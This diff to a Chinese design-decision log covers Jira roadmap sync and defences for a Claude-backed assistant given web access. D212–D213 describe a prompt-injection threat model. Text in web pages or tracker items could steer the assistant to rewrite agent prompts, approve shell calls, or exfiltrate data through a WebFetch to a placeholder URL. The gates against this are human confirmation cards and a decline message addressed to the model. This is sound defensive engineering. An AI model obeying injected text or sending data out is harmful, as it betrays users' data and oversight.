@@ -2581,3 +2581,79 @@
   - HTML 是單一檔案，CSS 寫在裡面，不帶 script、不連外，照目前選的單位畫：category 分組、色塊、這週、假日、同期數。軸的範圍跟頁面一樣從今天前後算；欄與色塊用佔整條軸的比例擺，打開的視窗多寬就撐多寬，比 roadmap 本身窄時橫向捲動（作者試用時看到固定寬度右邊空一截）。
 - 理由：資料已經在頁面上，再繞一趟 server 只是多一個端點要維護；三種格式都是同一份列資料的不同包裝。
 - 重新檢視：要排程匯出、或從 CLI 匯出時；要匯出到 Google Sheets 以外、需要 API 直接寫入的地方時。
+
+## D211 Roadmap 的 Jira 同步：讀 roadmap 時對帳，Start date 用沒翻譯的名字找
+
+- 背景：2026-12-25 做 roadmap 的 R4（D206）。接 Jira 的版子，epic 的外框、tag、category 要在 Jira 也看得到。實作時對 KAN（team-managed）實測了幾件事。
+- 實測（2026-12-25，KAN）：
+  - Start date 是 `customfield_10015`，`/field` 回的 `name` 依帳號語言翻成「開始日期」，`untranslatedName` 才是 `Start date`。原本寫的「依名字找」照字面做會找不到。
+  - label 不能有空白，Jira 回 400。`update` 的 `add`、`remove` 一個一個加減，不會蓋掉別的 label。
+  - team-managed 也能 `POST /component` 建 component，也能用 `PUT /issue` 掛到 epic 上，雖然 epic 的 createmeta、editmeta 都沒列 components。待驗證 2 有了答案：可以用。
+  - 改 epic 的欄位之後，`/search/jql` 立刻讀得到新值（連讀 12 次都沒有落後）；會落後的只有新建的 issue。
+  - 不在畫面上的欄位，Jira 回 400，訊息是 `Field '...' cannot be set. It is not on the appropriate screen, or unknown.`。
+  - 手上的 KAN、SPK 都是 team-managed，company-managed 的 Start date 名稱沒得測，待驗證 1 只答了一半。
+- 決定：
+  - core 的 Epic 多一個選填的 `plan`（Start date、Due date、label、component），TrackerPort 多 `planEpic`、component 的增改刪與 `roadmapDoctor`，都是選填，只有 jira-cloud 有。名稱不帶 Jira。
+  - 對帳在讀 roadmap 時做，不跟看板的 poll：roadmap 只在頁面、使用者 MCP 的 `list_roadmap` 與匯出看得到，每次讀都對一次帳，看到的一定是對過的。同一個版子一次只對一個，兩個人同時打開不會把 phase 挪兩次。
+  - 兩邊比對只看「Jira 的日期」與「phase 算出來的外框」，不另外記上次寫了什麼：欄位改了立刻讀得到，不會把剛寫的又當成別人改的。Jira 只有一邊有日期時，另一邊當作沒動；外框跟 Jira 不同就寫回 Jira，寫不進去的列在 roadmap 頁上方，不擋著讀。
+  - souzu 改 phase 時先寫 Jira 再存 store，Jira 拒絕就整個不存，不然下一次讀會被拉回 Jira 的日期。外框沒變就不寫。
+  - Start date 用 `untranslatedName`（沒有時用 `name`）等於 `Start date`、型別是 datepicker 找。站台沒有這個欄位時只寫 Due date：`EpicPlan.start` 是 null 代表有欄位但空著，沒有這個鍵代表 tracker 沒有開始日，對帳就不拿開始日比、也不寫（review 時抓到：原本會讓每個 phase 的修改都失敗）。
+  - Jira 只動一頭、而且越過了不只一段 phase 時，越過的每一段都切到新的邊界，外框一定等於 Jira 的日期（review 時抓到：原本只動第一段，外框對不上，souzu 會把 Jira 上的新日期寫回舊的）。
+  - 在設定裡把 category 從 label 換成 component、或改 label 前綴時，存設定前先搬：component 建好，每個 epic 身上舊的標記換成新的（review 時抓到：原本切過去舊分類全掉，之後放 epic 還會被 Jira 拒絕）。
+  - 對帳一次只跑一個：鎖是照 store 物件記的，server 給每個版子的是同一個轉發的 store，所以實際上是整台一次一個。某個版子的 Jira 慢，其他版子讀 roadmap 會跟著等。
+  - 已知沒處理：Jira 拒絕寫回（例如欄位不在畫面上）時，之後每次讀 roadmap 都會再試一次同樣的 PUT；souzu 寫完 Jira、還沒存進 store 的那一瞬間剛好有人讀 roadmap，phase 可能被挪了又被蓋回去。都等真的遇到再處理。
+  - category 寫成 label 時，名字裡的空白換成 `-`：`CDP Fundation` 寫成 `cat:CDP-Fundation`。從 Jira 讀到不認得的 `cat:` label 時，自動多一個 category，名字就是去掉前綴的那段，空白回不來。前綴與用 label 還是 component，存在 roadmap 設定的 `categoriesIn`，只有接 Jira 的版子的設定看得到這一項。
+  - 接 Jira 的版子，tag 與 category 以 Jira 為準，store 的 `roadmap_epic` 只記順序。
+  - 選 component 存設定時，先問 Jira 帳號有沒有 Administer projects，沒有就不存，說要給哪個權限。改名、刪除 category 時，component 也跟著改名、刪除。
+  - 欄位不在 epic 畫面上：`souzu doctor` 每個接 Jira 的版子用 epic 的 createmeta 檢查 Start date、Due date、label，缺的列成 warning；寫入時被拒，錯誤訊息說是哪個欄位（用顯示名）不在畫面上。原本寫的「Tracker 頁也說」沒做：category 的來源設在 roadmap 的齒輪，不在 Tracker 頁；roadmap 頁上方已經會列出寫不進去的 epic。不放進 `start`：engine 不靠 roadmap 也能跑，啟動路上不多打 Jira。
+  - Jira 上有日期、souzu 沒有 phase 的 epic，roadmap 畫一條虛線、寫著 No type 的 bar。有權限的人點它選一個種類，就在同樣的日子新增一段 phase。這一步不進 Undo：還原等於刪掉那段，Jira 的日期也會跟著清掉。
+- 理由：讀的時候對帳，不用為 roadmap 多一條背景工作，也不用在每一輪 poll 多打一次 Jira；用得到 roadmap 的時候才花那幾個請求。
+- 重新檢視：有 company-managed 專案可以測 Start date 的名稱與 component 時；Jira 的搜尋開始對欄位更新落後時（要改成記上次寫的值）；roadmap 需要在沒人打開時也跟 Jira 同步時（例如要通知）。
+
+## D212 助理與 agent 能上網，讀過網頁的回合不能改東西；使用者 MCP 補上 roadmap 設定
+
+- 後來：讀過網頁的回合「整回合不能改、下一回合再做」與「設定頁不開 tool」兩條被 D213 推翻，改成 server 扣住、人在對話框確認。
+
+- 背景：2026-12-25 作者：助理跟 agent 背後都是 Claude，該上網就上網，不要限制；畫面是給習慣點按鈕的人用的，新一代的人可能聊天就做完全部的事；不要有太多沒用的 MCP，但助理該有權限做那些事（plan.md 的 AS2）。待釐清 11 問：上網之後的寫入怎麼擋 prompt injection。
+- 決定：
+  - 助理：claude 的 `--tools` 從空的改成 `WebSearch,WebFetch`，`--allowedTools` 也放行這兩個。shell、檔案照舊沒有（D205 的理由不變）。
+  - engine 派的 agent：claude 新 agent 的預設 Allowed tools 多 `WebSearch`、`WebFetch`，已經存好的 agent 不動，要的人在 Agents 頁加；codex 帶 `-c web_search="live"`（不帶時是 `cached`，只搜快取的索引）。
+  - 待釐清 11 定成「上網跟寫入分兩個回合」，由 engine 擋：assistant 看到回合裡有 WebSearch 或 WebFetch 的 tool 事件，就把那把回合 token 記下來；`/mcp` 帶著這把 token 進來時，使用者 MCP 只有讀的 tool（`list_*`、`get_*`）照常，其他全部回錯，叫它把要改的講出來、下一回合再做。下一回合要人回話才會開始，人看過清單才寫。不登入的模式也擋，看的是 Authorization 標頭裡的 token。預設 prompt 也講了這條，讓它第一回合就直接列給人看，不用先撞牆。
+  - 不選「寫入前跟人確認一次」：回合中途沒有人可以問（D205），要做就得多一套中途確認的機制；分兩回合用現成的對話就做得到。
+  - 盤點使用者 MCP（AS2 的 (2)）：看板上每天在做的事都要有 tool。缺的補了兩支：`update_roadmap_settings`（推翻 D206、D208 的「roadmap 設定與 holiday 不進使用者 MCP」）、唯讀的 `get_flow`（助理能照實說明流程，權限跟流程頁一樣是 `admin`、`maintainer`）。其餘看板上的操作原本就都有。沒有拿掉任何一支：每支都對得到看板上的一個操作。
+  - 流程照舊不能從 MCP 改（D57、D91 的例外留著）：原本做了 `update_flow`，寫完對 security-and-auth.md 才看到這條的理由。使用者的 AI 會讀 item，item 是任何能寫 tracker 的人都能塞字的；被帶偏的 AI 改了規則的 prompt，等於讓寫卡片的人指揮有 shell 的 agent，比改卡片資料重一級。上網的閘只擋網頁，擋不到 item，所以收回。roadmap 設定沒有這個問題：phase 種類、tag、假日不會指揮 agent。
+  - 仍然只在齒輪裡改、不開 tool 的：流程（上一條）、General（整台的 poll 與上限）、Tracker、Store、Agents、Repositories、Assistant、Boards（版子與誰看得到）、Accounts 與個人 API token、設定匯出匯入。理由分三種：帶著 token、密碼、金鑰，開成 tool 就得讓它們經過對話與模型（Tracker、Store、Repositories、Agents 的 env、Accounts 的密碼、匯出檔）；會改到 AI 自己或 agent 能做什麼、誰能做什麼，被夾帶的指令最想打的就是這裡（流程的 prompt、Agents 的權限、Assistant 自己的 prompt 與 agent、Boards 的可見範圍、Accounts 的 access，D90）；整台裝好就很少再動（General、Store）。
+- 實測：
+  - `pnpm test` 1149 條過、6 條 skip。新的有：讀過網頁的回合改東西被拒、下一回合照常；token 記得讀過網頁、回合結束就忘；MCP 設假日、給了的欄位才換、壞的假日被拒、`get_flow` 讀得到而沒有 `update_flow`；claude 助理的 `--tools`；agent 預設多兩個 web tool。
+  - 另起一台不登入的暫時 engine，用真的 claude 當助理，問「查 2027 年台灣的國定假日，設進 roadmap 的假日」。第一回合依序叫了 `list_roadmap`、`WebSearch`、`WebFetch`，列出 12 段，說這回合上過網不能改；回「好，照這份設進去」，第二回合叫 `update_roadmap_settings`，12 段都寫進去了。日期是它從網路上查的，沒有拿去對人事行政總處的原表。
+  - 再叫它「查完直接加、我授權同一輪寫入」，它照 prompt 自己停下來、沒有去叫寫入的 tool，所以真機上沒有逼出被擋的那一下，擋的路徑只由 server 的測試驗過。
+- 擋不到的（review 時列出，留給作者決定要不要再收）：
+  - 外洩：WebFetch 本身就能往外送，讀了看板之後 fetch `https://某網站/?d=<資料>` 就送出去了。叫它這樣做的字可以藏在網頁，也可以藏在 item 裡。以前助理沒有任何對外的路。
+  - 閘只包 souzu 的使用者 MCP。助理用的 agent 自己掛的 `mcpServers`（例如 GitHub 的），上網之後照樣能寫。要擋得在 CLI 那邊拿掉它們，回合中途做不到。
+  - 真的要收緊的方向：WebFetch 只准某些網域（`WebFetch(domain:...)`），或助理用的 agent 不掛別的 MCP server。
+- 代價：要上網的修改一定是兩回合，多等一次 CLI 起來。已經存好的 claude agent 沒有自動多 web tool。
+- 重新檢視：回合中途能問人的時候（D205 的重新檢視條件），可以改成寫入前問一次；有人要從聊天管帳號或版子時，先想清楚密碼與可見範圍怎麼不經過模型；codex 能把 shell 關掉時（`[features] shell_tool`）重看它能不能當助理。
+
+## D213 設定頁都開成使用者 MCP 的 tool；助理改設定、刪東西、上網後改東西要人在對話框確認
+
+- 背景：2026-12-25 作者看完 D212：「大部分東西沒什麼好擋的，頂多需要使用者二次確認，但應該都要可以做」；secret 不經過對話，可以引導使用者自己去設定頁操作。
+- 決定：
+  - 設定頁都有 tool（`packages/server/src/mcp-settings.ts`），呼叫跟頁面同一支：`update_flow`、`push_statuses`（不帶 `apply` 只預覽）、`get_general`/`update_general`、`get_tracker`/`update_tracker`、`get_store`/`update_store`、`get_agents`/`update_agents`（存完回 check 的結果）、`get_repos`/`update_repos`、`get_assistant`/`update_assistant`、`update_boards`（`list_boards` 對 admin 多回 `people`）、`list_accounts`、`add_accounts`/`update_account`/`delete_account`（有登入時才有）、`export_settings`/`import_settings`（engine 有匯出入時才有）。權限跟各自的頁面一樣。`get_flow` 不再是唯讀說明。
+  - 確認由 server 扣：助理那回合的 token 打 `/mcp` 時，`createMcpServer` 拿到一個 `guard`，把 `registerTool` 包一層。改設定的（`SETTINGS_WRITES`）、名字是 `delete_` 開頭的、`approve_permission`（放行 engine agent 等著的呼叫，例如一行 shell，`always` 還會改 agent 的白名單）、`push_statuses` 帶 `apply: true` 的、`update_roadmap_settings` 帶 `categoriesIn` 的（會改 tracker 上每個 epic 的 label 或 component），以及這段對話讀過網頁之後任何不在讀取清單裡的 tool，先呼叫 `guard.confirm`。assistant 把這次呼叫記在回覆的 `asks`，從對話的 SSE 送一個 `ask`，對話框畫一張卡（tool 名、完整參數、Decline／Confirm），人按了打 `POST /api/assistant/chat/answer`。Confirm 才執行；Decline 回錯：`the person declined this: do not try it another way, ask them what they want instead`。回合結束時還沒回答的全部當作拒絕。只有說話的那個人能回答自己的卡。
+  - 讀過網頁不再整回合拒絕：任何寫入都跳卡，人看過參數再按。D212 的「分兩回合」拿掉，預設 prompt 跟著改。「讀過網頁」記在對話上，不是回合上：下一回合接著同一個 CLI session，網頁的字還在模型的 context 裡，所以要等 New chat 清掉對話才解除。
+  - `update_*` 收 `version`（`get_*` 與 admin 的 `list_boards` 會回），照原樣交給存檔比對，不在 handler 裡讀當下的版本：卡片等人的時候有人在頁面上存了，按確認會被拒絕，不會蓋掉。沒帶 `version` 而已經存過的，一樣被拒。
+  - 平常的看板操作（移卡、留言、建 item、排 roadmap、建 sprint）不跳卡：每一步都要按，聊天就沒意義了。
+  - secret 不經過對話：讀的 tool 跟頁面一樣只回 `secretsSet`；寫的 tool 用該 plugin 表單的 `secret`、`secrets` 欄位檢查，填了值就整個拒絕，訊息叫 AI 請人到那一頁填；留空沿用原本的值。`update_repos` 的私鑰一樣只收空字串。建 souzu 自己管密碼的帳號、重設密碼、個人 API token 不開 tool。`import_settings` 不收 secret：檔案裡直接寫出值的 secret 欄位與私鑰整份拒絕（`applyImport` 的 `literals: false`），留空的沿用這台的值，寫成 `${VAR}` 的照 D167 讀這台的環境變數，值不經過對話。
+  - 只有助理被扣：使用者自己的 AI client 拿個人 API token 打 `/mcp`，那個 client 自己每個 tool 都會問人，server 不再扣一次。
+- 沒選的做法：
+  - 靠 prompt 叫 AI 改之前先問：被 item 或網頁帶偏的 AI 不會照做，等於沒擋。
+  - 走 claude 的 `--permission-prompt-tool`，把要確認的 tool 拿出 `allowedTools`：`allowedTools` 是起 CLI 時就定的，回合中途讀了網頁之後改不了；而且只有 claude 有。扣在 server，哪個 runner 都一樣。
+  - secret 經過對話但人按確認：值一進對話就留在 CLI 存在硬碟上的 session 紀錄裡，按確認收不回來。
+- 這道閘的限制：
+  - 確認卡就是全部的防線。例如把 tracker 網址換掉、token 留空沿用，engine 就會拿這把 token 去打新網址；匯入檔裡寫 `${VAR}` 會展開這台的環境變數。卡片列出完整參數，人要看過再按。
+  - D212 列的外洩（WebFetch 往外送）與助理 agent 自己掛的 `mcpServers` 照舊擋不到。
+  - 等確認的時間算在 CLI 的 MCP 等候時限裡：助理的 souzu MCP 跟 Run 一樣帶 24 小時的 `timeout`（D107），不帶的話 claude 會在 1800 秒沒回應時斷掉；人離開頁面，回合停掉，卡片當作拒絕。
+- review 時補的（獨立的 reviewer 抓到，都修了）：`approve_permission` 原本不跳卡，被 item 帶偏的助理能替 agent 放行 shell，`always` 還改白名單；`import_settings` 原本只擋另外填的 secret，檔案裡寫出的值照收；讀過網頁的標記原本只活一個回合；`update_*` 原本在確認之後才讀版本，等卡片時別人存的會被蓋掉；回合剛結束才到的呼叫會掛著沒人能答。`update_roadmap_settings` 換 `categoriesIn` 也改成要確認。
+  - 還留著的：`get_agents` 回的 claude-cli `mcpServers`、`settings` 這類 json 欄位不是表單上的 secret，裡面要是寫了 token，會照樣回到對話裡，跟 Agents 頁顯示的一樣（D106 的分類沒變）。
+- 實測：`pnpm test` 1150 條過、6 條 skip。新的有：assistant 記讀過網頁、卡片的確認、別人不能回答、回合結束未答的當拒絕；走 `/mcp` 的整條路：讀過網頁後 `create_item` 跳卡、拒絕之後回錯，下一回合 `create_item` 不跳卡、`update_assistant` 跳卡、確認之後真的存進去；`update_flow` 存得進去、版本加一；`update_agents` 收到填了值的 API key 整個拒絕、留空才存。E2E（sqlite）：假的助理「上網」後建 sprint，對話框跳卡，Decline 之後回覆說被拒，Confirm 之後呼叫走到看板。
+- 重新檢視：有人覺得卡片跳太多或太少時，調 `SETTINGS_WRITES` 與 `delete_` 的規則；助理的 agent 能限制 WebFetch 網域時，重看外洩那條。
